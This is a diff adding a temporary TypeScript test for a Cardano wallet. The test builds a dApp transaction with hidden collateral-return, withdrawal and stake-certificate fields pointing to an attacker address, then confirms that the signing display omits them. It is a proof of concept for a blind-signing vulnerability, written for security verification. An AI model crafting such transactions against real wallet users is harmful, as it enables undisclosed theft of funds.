@@ -1,0 +1,280 @@
+/* eslint-disable @typescript-eslint/no-unsafe-member-access */
+/* eslint-disable @typescript-eslint/no-unsafe-call */
+/* eslint-disable @typescript-eslint/no-unsafe-assignment */
+/* eslint-disable @typescript-eslint/no-explicit-any */
+/**
+ * TEMP verification test for t55-v1 (deleted after the run).
+ *
+ * Fact under test: for a Cardano dApp signTx request, the encodedTx produced by
+ * dAppUtils.convertCborTxToEncodeTx (cardano-coin-selection-asmjs dapp.js) and the
+ * display built by Vault.buildDecodedTx only carry body.inputs / body.outputs / fee
+ * (plus a parsed `staking` sidecar that the display never renders). Collateral
+ * inputs, collateral return, withdrawals and certificates that ARE present in the
+ * signed body bytes are invisible in the confirmation display.
+ */
+import * as CSL from '@emurgo/cardano-serialization-lib-nodejs';
+import { dAppUtils } from '@onekeyfe/cardano-coin-selection-asmjs';
+
+import Vault from '../Vault';
+
+const NETWORK_ID = 0; // testnet
+
+const keyHash = (byte: number) =>
+  CSL.Ed25519KeyHash.from_bytes(Buffer.alloc(28, byte));
+
+const userAddress = CSL.BaseAddress.new(
+  NETWORK_ID,
+  CSL.Credential.from_keyhash(keyHash(1)),
+  CSL.Credential.from_keyhash(keyHash(2)),
+)
+  .to_address()
+  .to_bech32('addr_test');
+
+const merchantAddress = CSL.EnterpriseAddress.new(
+  NETWORK_ID,
+  CSL.Credential.from_keyhash(keyHash(3)),
+)
+  .to_address()
+  .to_bech32('addr_test');
+
+// DISTINCT attacker address: collateral-return receiver / output owner
+const attackerAddress = CSL.EnterpriseAddress.new(
+  NETWORK_ID,
+  CSL.Credential.from_keyhash(keyHash(4)),
+)
+  .to_address()
+  .to_bech32('addr_test');
+
+const attackerAddressHex = Buffer.from(
+  CSL.Address.from_bech32(attackerAddress).to_bytes(),
+).toString('hex');
+
+const userRewardAddress = CSL.RewardAddress.new(
+  NETWORK_ID,
+  CSL.Credential.from_keyhash(keyHash(2)),
+);
+
+const attackerStakeHashHex = Buffer.from(
+  keyHash(4).to_bytes(),
+).toString('hex');
+
+const INPUT_HASH = Buffer.alloc(32, 9);
+const COLLATERAL_HASH = Buffer.alloc(32, 7);
+const INPUT_HASH_HEX = Buffer.from(INPUT_HASH).toString('hex');
+
+function buildBody(opts: { withdrawal: boolean; cert: boolean }) {
+  const inputs = CSL.TransactionInputs.new();
+  inputs.add(
+    CSL.TransactionInput.new(
+      CSL.TransactionHash.from_bytes(INPUT_HASH),
+      0,
+    ),
+  );
+
+  const outputs = CSL.TransactionOutputs.new();
+  // [0] normal transfer shown to the user: 2 ADA to the merchant/dApp
+  outputs.add(
+    CSL.TransactionOutput.new(
+      CSL.Address.from_bech32(merchantAddress),
+      CSL.Value.new(CSL.BigNum.from_str('2000000')),
+    ),
+  );
+  // [1] change back to the user (filtered out by `isChange`)
+  outputs.add(
+    CSL.TransactionOutput.new(
+      CSL.Address.from_bech32(userAddress),
+      CSL.Value.new(CSL.BigNum.from_str('8830000')),
+    ),
+  );
+
+  const body = CSL.TransactionBody.new_tx_body(
+    inputs,
+    outputs,
+    CSL.BigNum.from_str('170000'),
+  );
+
+  // Hidden field 1: collateral input (another user UTXO) ...
+  const collateralInputs = CSL.TransactionInputs.new();
+  collateralInputs.add(
+    CSL.TransactionInput.new(
+      CSL.TransactionHash.from_bytes(COLLATERAL_HASH),
+      1,
+    ),
+  );
+  body.set_collateral(collateralInputs);
+  // ... with the collateral return going to the ATTACKER address
+  body.set_collateral_return(
+    CSL.TransactionOutput.new(
+      CSL.Address.from_bech32(attackerAddress),
+      CSL.Value.new(CSL.BigNum.from_str('4800000')),
+    ),
+  );
+  body.set_total_collateral(CSL.BigNum.from_str('200000'));
+
+  // Hidden field 2 (case A): withdrawal from the USER's reward account
+  if (opts.withdrawal) {
+    const withdrawals = CSL.Withdrawals.new();
+    withdrawals.insert(userRewardAddress, CSL.BigNum.from_str('1000000'));
+    body.set_withdrawals(withdrawals);
+  }
+
+  // Hidden field 2 (case B): stake registration for the ATTACKER stake key
+  if (opts.cert) {
+    const certs = CSL.Certificates.new();
+    certs.add(
+      CSL.Certificate.new_stake_registration(
+        CSL.StakeRegistration.new(
+          CSL.Credential.from_keyhash(keyHash(4)),
+        ),
+      ),
+    );
+    body.set_certs(certs);
+  }
+
+  return body;
+}
+
+async function encodeThroughRealDappUtils(body: CSL.TransactionBody) {
+  return dAppUtils.convertCborTxToEncodeTx({
+    txHex: Buffer.from(body.to_bytes()).toString('hex'),
+    utxos: [
+      {
+        tx_hash: INPUT_HASH_HEX,
+        tx_index: 0,
+        output_index: 0,
+        address: userAddress,
+        path: "m/1852'/1815'/0'/0/0",
+        amount: [{ unit: 'lovelace', quantity: '10000000' }],
+        datum_hash: null,
+      },
+    ],
+    addresses: [userAddress],
+    changeAddress: { address: userAddress },
+    isSignOnly: true,
+  } as any);
+}
+
+function buildVaultStub() {
+  const vault: any = new Vault({
+    networkId: 'cardano--main',
+    accountId: '',
+    isChainOnly: true,
+    backgroundApi: {
+      serviceToken: {
+        getToken: async () => ({
+          name: 'Cardano',
+          symbol: 'ADA',
+          logoURI: '',
+          decimals: 6,
+        }),
+      },
+    },
+  } as any);
+  vault.accountId = 't55-account';
+  vault.getNetwork = async () => ({
+    decimals: 6,
+    symbol: 'ADA',
+    feeMeta: { decimals: 6 },
+  });
+  vault.getAccount = async () => ({
+    address: userAddress,
+    xpub: 't55-xpub',
+    path: "m/1852'/1815'/0'",
+    addresses: { '2/0': userRewardAddress.to_address().to_bech32('stake_test') },
+  });
+  return vault;
+}
+
+function displayProjection(decodedTx: any) {
+  return JSON.stringify({
+    actions: decodedTx.actions,
+    to: decodedTx.to,
+    nativeAmount: decodedTx.nativeAmount,
+    nativeAmountValue: decodedTx.nativeAmountValue,
+    totalFeeInNative: decodedTx.totalFeeInNative,
+  });
+}
+
+describe.each([
+  ['withdrawal', { withdrawal: true, cert: false }],
+  ['stake-registration cert', { withdrawal: false, cert: true }],
+])('t55-v1 Cardano dApp signTx: hidden %s', (_label, opts) => {
+  it('display shows only outputs+fee while signed body carries collateral/withdrawal/cert', async () => {
+    const body = buildBody(opts);
+
+    // ---- real conversion path: dapp.js convertCborTxToEncodeTx ----
+    const encodedTx: any = await encodeThroughRealDappUtils(body);
+
+    // encodedTx mirrors exactly the body inputs/outputs/fee ...
+    expect(encodedTx.inputs.map((i: any) => i.tx_hash)).toEqual([
+      INPUT_HASH_HEX,
+    ]);
+    expect(encodedTx.outputs.map((o: any) => o.address)).toEqual([
+      merchantAddress,
+      userAddress,
+    ]);
+    expect(encodedTx.fee).toBe('170000');
+
+    // ... and carries NO collateral / withdrawal / cert field
+    expect(JSON.stringify(Object.keys(encodedTx))).not.toMatch(
+      /collateral|withdraw/i,
+    );
+    expect(encodedTx.outputs.map((o: any) => o.address)).not.toContain(
+      attackerAddress,
+    );
+
+    // the bytes that get signed are the whole body, hidden fields included
+    expect(encodedTx.tx.body).toBe(
+      Buffer.from(body.to_bytes()).toString('hex'),
+    );
+    const signedBody = CSL.TransactionBody.from_bytes(
+      Buffer.from(encodedTx.tx.body, 'hex'),
+    );
+    expect(signedBody.collateral()!.len()).toBe(1);
+    expect(signedBody.collateral_return()!.address().to_bech32()).toBe(
+      attackerAddress,
+    );
+    expect(signedBody.total_collateral()!.to_str()).toBe('200000');
+    if (opts.withdrawal) {
+      expect(signedBody.withdrawals()!.len()).toBe(1);
+    }
+    if (opts.cert) {
+      expect(signedBody.certs()!.len()).toBe(1);
+      expect(signedBody.certs()!.get(0).kind()).toBe(
+        CSL.CertificateKind.StakeRegistration,
+      );
+    }
+
+    // ---- real display path: Vault.buildDecodedTx ----
+    const decodedTx = await buildVaultStub().buildDecodedTx({
+      unsignedTx: { encodedTx } as any,
+    });
+
+    expect(decodedTx.actions.map((a: any) => a.type)).toEqual([
+      'ASSET_TRANSFER',
+    ]);
+    const transfer = (decodedTx.actions[0] as any).assetTransfer;
+    expect(transfer.sends).toHaveLength(1);
+    expect(transfer.sends[0].to).toBe(merchantAddress);
+    expect(transfer.sends[0].amountValue).toBe('2000000');
+    expect(decodedTx.to).toBe(merchantAddress);
+    expect(decodedTx.nativeAmountValue).toBe('2000000');
+    expect(decodedTx.totalFeeInNative).toBe('0.17');
+
+    // no staking action even for the certificate case
+    expect(decodedTx.actions.some((a: any) => a.type === 'INTERNAL_STAKE')).toBe(
+      false,
+    );
+
+    // attacker collateral address, user reward address, collateral,
+    // withdrawal and certificate are absent from everything the UI shows
+    const shown = displayProjection(decodedTx);
+    expect(shown).not.toContain(attackerAddress);
+    expect(shown).not.toContain(attackerAddressHex);
+    expect(shown).not.toContain(attackerStakeHashHex);
+    expect(shown).not.toContain(userRewardAddress.to_address().to_bech32('stake_test'));
+    expect(shown.toLowerCase()).not.toContain('collateral');
+    expect(shown.toLowerCase()).not.toContain('withdraw');
+    expect(shown.toLowerCase()).not.toContain('certificate');
+  });
+});
